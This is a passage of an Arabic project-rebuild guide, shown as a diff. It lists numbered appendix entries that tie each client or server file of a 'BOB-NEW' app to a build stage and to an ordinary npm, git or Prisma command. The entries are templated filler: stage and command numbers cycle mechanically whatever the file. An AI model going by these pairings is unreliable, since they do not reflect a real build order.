+- الأمر المرجعي هنا هو رقم 29 (`npx shadcn@latest init`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 234: server/src/cli/chat/types.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/chat/types.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 6 (بناء محرك CLI)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 30 (`npm run lint`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 235: server/src/cli/tools/tool-registry.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/tools/tool-registry.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 7 (بناء محرك الذكاء الاصطناعي)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 31 (`npm run build`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 236: server/src/cli/tools/tool-selector.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/tools/tool-selector.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 8 (بناء واجهة الويب)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 32 (`npm run dev`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 237: server/src/cli/commands/ai/setup.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/commands/ai/setup.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 9 (التشغيل المحلي والفحص)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 33 (`git init`) من الفصل 19، وينفذ في مجلد BOB-NEW.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 238: server/src/cli/commands/ai/doctor.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/commands/ai/doctor.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 10 (النشر على المنصات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 34 (`git add .`) من الفصل 19، وينفذ في مجلد BOB-NEW.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 239: server/src/cli/commands/ai/history.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/commands/ai/history.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 11 (نشر الحزمة على npm)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 35 (`git commit -m init-rebuild`) من الفصل 19، وينفذ في مجلد BOB-NEW.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 240: server/src/cli/commands/ai/wakeUp.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/commands/ai/wakeUp.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 0 (تجهيز الجهاز والأدوات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 36 (`git branch -M main`) من الفصل 19، وينفذ في مجلد BOB-NEW.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 241: server/src/cli/commands/auth/login.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/commands/auth/login.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 1 (تأسيس مجلدات المشروع)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 37 (`git remote add origin YOUR-URL`) من الفصل 19، وينفذ في مجلد BOB-NEW.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 242: server/src/config/agent.config.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/config/agent.config.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 2 (تهيئة السيرفر وحزمه)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 38 (`git push -u origin main`) من الفصل 19، وينفذ في مجلد BOB-NEW.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 243: server/src/config/tool.config.ts
+
+- الملف حُذف من المستودع الأساسي: لم يعد أي ملف يستورده، فارجع لبطاقة 64 في الفصل 18 ولا تنشئه في مشروعك الجديد.
+
+### ملحق توثيقي موسع 244: server/src/config/local-tools.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/config/local-tools.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 4 (بناء طبقة الإعداد والأمان)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 40 (`npm version patch`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 245: server/src/config/power-tools.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/config/power-tools.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 5 (بناء واجهة API)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 41 (`npm publish --access public`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 246: client/package.json
+
+- هذه الفقرة تابعة لبطاقة الملف `client/package.json` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 6 (بناء محرك CLI)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 1 (`node --version`) من الفصل 19، وينفذ في مجلد أي مجلد.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 247: client/tsconfig.json
+
+- هذه الفقرة تابعة لبطاقة الملف `client/tsconfig.json` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 7 (بناء محرك الذكاء الاصطناعي)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 2 (`npm --version`) من الفصل 19، وينفذ في مجلد أي مجلد.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 248: client/next.config.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `client/next.config.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 8 (بناء واجهة الويب)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 3 (`git --version`) من الفصل 19، وينفذ في مجلد أي مجلد.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 249: client/postcss.config.mjs
+
+- هذه الفقرة تابعة لبطاقة الملف `client/postcss.config.mjs` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 9 (التشغيل المحلي والفحص)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 4 (`mkdir BOB-NEW`) من الفصل 19، وينفذ في مجلد بجانب الملف الأساسي.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 250: client/.env.example
+
+- هذه الفقرة تابعة لبطاقة الملف `client/.env.example` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 10 (النشر على المنصات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 5 (`cd BOB-NEW`) من الفصل 19، وينفذ في مجلد المجلد الأب.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 251: client/app/layout.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/layout.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 11 (نشر الحزمة على npm)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 6 (`mkdir server client`) من الفصل 19، وينفذ في مجلد BOB-NEW.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 252: client/app/page.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/page.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 0 (تجهيز الجهاز والأدوات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 7 (`cd server`) من الفصل 19، وينفذ في مجلد BOB-NEW.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 253: client/app/globals.css
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/globals.css` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 1 (تأسيس مجلدات المشروع)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 8 (`npm init -y`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 254: client/app/(auth)/layout.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/(auth)/layout.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 2 (تهيئة السيرفر وحزمه)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 9 (`npm install express cors dotenv`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 255: client/app/(auth)/sign-in/page.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/(auth)/sign-in/page.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 3 (إعداد قاعدة البيانات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 10 (`npm install better-auth`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 256: client/app/approve/page.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/approve/page.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 4 (بناء طبقة الإعداد والأمان)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 11 (`npm install prisma @prisma/client @prisma/adapter-pg pg`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 257: client/app/device/page.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/device/page.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 5 (بناء واجهة API)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 12 (`npm install ai @ai-sdk/google @ai-sdk/openai @ai-sdk/anthropic @ai-sdk/openai-compatible`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 258: client/app/dashboard/page.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/dashboard/page.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 6 (بناء محرك CLI)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 13 (`npm install commander @clack/prompts chalk yocto-spinner boxen figlet marked marked-terminal open`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 259: client/app/dashboard/[id]/page.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/dashboard/[id]/page.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 7 (بناء محرك الذكاء الاصطناعي)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 14 (`npm install -D typescript tsx nodemon @types/node @types/express @types/cors @types/pg @types/figlet ts-node`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 260: client/app/profile/page.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/profile/page.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 8 (بناء واجهة الويب)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 15 (`npx tsc --init`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 261: client/app/settings/page.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/app/settings/page.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 9 (التشغيل المحلي والفحص)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 16 (`npx prisma init`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 262: client/lib/env.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `client/lib/env.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 10 (النشر على المنصات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 17 (`npx prisma generate`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 263: client/lib/auth-client.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `client/lib/auth-client.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 11 (نشر الحزمة على npm)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 18 (`npx prisma db push`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 264: client/lib/api.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `client/lib/api.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 0 (تجهيز الجهاز والأدوات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 19 (`npm run typecheck`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 265: client/lib/conversations.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `client/lib/conversations.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 1 (تأسيس مجلدات المشروع)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 20 (`npm run build`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 266: client/lib/utils.ts
+
+- الملف حُذف من المستودع الأساسي: لم يعد أي ملف يستورده، فارجع لبطاقة 87 في الفصل 18 ولا تنشئه في مشروعك الجديد.
+
+### ملحق توثيقي موسع 267: client/components/site-header.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/components/site-header.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 3 (إعداد قاعدة البيانات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 22 (`node dist/cli/main.js setup`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 268: client/components/dashboard-shell.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/components/dashboard-shell.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 4 (بناء طبقة الإعداد والأمان)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 23 (`node dist/cli/main.js doctor`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 269: client/components/conversation-card.tsx
+
+- هذه الفقرة تابعة لبطاقة الملف `client/components/conversation-card.tsx` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 5 (بناء واجهة API)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 24 (`node dist/cli/main.js login`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 270: server/package.json
+
+- هذه الفقرة تابعة لبطاقة الملف `server/package.json` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 6 (بناء محرك CLI)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 25 (`node dist/cli/main.js up`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 271: server/tsconfig.json
+
+- هذه الفقرة تابعة لبطاقة الملف `server/tsconfig.json` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 7 (بناء محرك الذكاء الاصطناعي)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 26 (`cd ../client`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 272: server/tsconfig.build.json
+
+- هذه الفقرة تابعة لبطاقة الملف `server/tsconfig.build.json` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 8 (بناء واجهة الويب)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 27 (`npx create-next-app@latest . --typescript --tailwind --app --eslint`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 273: server/tsconfig.scripts.json
+
+- هذه الفقرة تابعة لبطاقة الملف `server/tsconfig.scripts.json` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 9 (التشغيل المحلي والفحص)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 28 (`npm install better-auth`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 274: server/prisma.config.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/prisma.config.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 10 (النشر على المنصات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 29 (`npx shadcn@latest init`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 275: server/prisma/schema.prisma
+
+- هذه الفقرة تابعة لبطاقة الملف `server/prisma/schema.prisma` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 11 (نشر الحزمة على npm)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 30 (`npm run lint`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 276: server/.env.example
+
+- هذه الفقرة تابعة لبطاقة الملف `server/.env.example` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 0 (تجهيز الجهاز والأدوات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 31 (`npm run build`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 277: server/render.yaml
+
+- هذه الفقرة تابعة لبطاقة الملف `server/render.yaml` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 1 (تأسيس مجلدات المشروع)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 32 (`npm run dev`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 278: server/.npmignore
+
+- هذه الفقرة تابعة لبطاقة الملف `server/.npmignore` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 2 (تهيئة السيرفر وحزمه)، فلا تنفذها قبل إتمام ما قبلها.
